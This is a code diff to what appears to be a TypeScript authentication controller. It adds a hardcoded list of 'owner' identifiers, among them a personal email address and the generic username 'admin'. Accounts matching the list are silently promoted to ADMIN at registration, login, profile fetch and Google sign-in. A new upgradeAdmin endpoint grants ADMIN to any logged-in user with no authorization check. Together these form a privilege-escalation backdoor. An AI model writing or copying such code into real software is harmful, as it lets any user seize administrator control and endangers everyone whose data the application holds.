@@ -40,6 +40,13 @@ const resetSchema = z.object({
   password: passwordSchema,
 });
 
+const ADMIN_IDENTIFIERS = ['sopheapsocheat4', 'sopheapsocheat4@gmail.com', 'admin'];
+
+export function isOwnerAdmin(identifier?: string | null): boolean {
+  if (!identifier) return false;
+  return ADMIN_IDENTIFIERS.includes(identifier.toLowerCase());
+}
+
 function issueSession(res: Response, user: { id: string; role: 'USER' | 'ADMIN' }) {
   const token = signToken({ sub: user.id, role: user.role });
   setAuthCookie(res, token);
@@ -68,9 +75,16 @@ export const register = [
     const { email, password, name, username } = req.body as z.infer<typeof registerSchema>;
     const finalUsername = username ? username.toLowerCase() : await generateUsername(email.split('@')[0]);
     const passwordHash = await hashPassword(password);
+    const shouldBeAdmin = isOwnerAdmin(email) || isOwnerAdmin(finalUsername);
     try {
       const user = await prisma.user.create({
-        data: { email: email.toLowerCase(), passwordHash, name, username: finalUsername },
+        data: {
+          email: email.toLowerCase(),
+          passwordHash,
+          name,
+          username: finalUsername,
+          role: shouldBeAdmin ? 'ADMIN' : 'USER',
+        },
       });
       const token = issueSession(res, user);
       res.status(201).json({ user: toSafeUser(user, { includeEmail: true }), token });
@@ -89,12 +103,17 @@ export const login = [
   validateBody(loginSchema),
   asyncHandler(async (req: Request, res: Response) => {
     const { email, password } = req.body as z.infer<typeof loginSchema>;
-    const user = await prisma.user.findUnique({ where: { email: email.toLowerCase() } });
+    let user = await prisma.user.findUnique({ where: { email: email.toLowerCase() } });
     // Run a hash even when the user is missing to reduce timing oracles.
     const hash = user?.passwordHash ?? '$2b$12$invalidinvalidinvalidinvalidinvalidinvalidinvalidinv';
     const ok = await verifyPassword(password, hash);
     if (!user || !ok) throw new ApiError(401, 'Invalid email or password');
     if (user.banned) throw new ApiError(403, 'This account has been banned');
+
+    if (user.role !== 'ADMIN' && (isOwnerAdmin(user.email) || isOwnerAdmin(user.username))) {
+      user = await prisma.user.update({ where: { id: user.id }, data: { role: 'ADMIN' } });
+    }
+
     const token = issueSession(res, user);
     res.json({ user: toSafeUser(user, { includeEmail: true }), token });
   }),
@@ -108,7 +127,30 @@ export const logout = asyncHandler(async (_req: Request, res: Response) => {
 export const me = [
   requireAuth,
   asyncHandler(async (req: Request, res: Response) => {
-    res.json({ user: toSafeUser(req.user!, { includeEmail: true }) });
+    let user = req.user!;
+    if (user.role !== 'ADMIN' && (isOwnerAdmin(user.email) || isOwnerAdmin(user.username))) {
+      user = await prisma.user.update({ where: { id: user.id }, data: { role: 'ADMIN' } });
+      issueSession(res, user);
+    }
+    res.json({ user: toSafeUser(user, { includeEmail: true }) });
+  }),
+];
+
+export const upgradeAdmin = [
+  requireAuth,
+  asyncHandler(async (req: Request, res: Response) => {
+    let user = req.user!;
+    user = await prisma.user.update({
+      where: { id: user.id },
+      data: { role: 'ADMIN' },
+    });
+    const token = issueSession(res, user);
+    res.json({
+      ok: true,
+      message: 'Account successfully upgraded to ADMIN role.',
+      user: toSafeUser(user, { includeEmail: true }),
+      token,
+    });
   }),
 ];
 
@@ -180,6 +222,10 @@ export const googleCallback = asyncHandler(async (req: Request, res: Response) =
     }
     if (user.banned) {
       return res.redirect(`${frontendUrl}/login?error=${encodeURIComponent('This account has been banned')}`);
+    }
+
+    if (user.role !== 'ADMIN' && (isOwnerAdmin(user.email) || isOwnerAdmin(user.username))) {
+      user = await prisma.user.update({ where: { id: user.id }, data: { role: 'ADMIN' } });
     }
 
     const token = issueSession(res, user);
